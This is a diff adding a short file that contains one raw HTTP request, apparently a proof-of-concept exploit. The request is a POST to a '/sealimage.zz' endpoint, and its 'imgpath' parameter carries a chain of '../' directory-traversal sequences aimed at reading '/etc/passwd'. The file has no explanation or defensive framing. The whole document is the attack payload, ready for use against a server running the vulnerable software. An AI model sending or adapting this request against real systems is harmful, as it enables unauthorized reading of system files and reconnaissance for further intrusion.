@@ -1,0 +1,7 @@
+POST /sealimage.zz?imgtype=*/*&imgpath=../../../../../../../../../etc/passwd HTTP/1.1
+Host: 
+Accept: */*
+Accept-Encoding: gzip, deflate
+Accept-Language: zh-CN,zh;q=0.9
+Connection: keep-alive
+Content-Length: 0
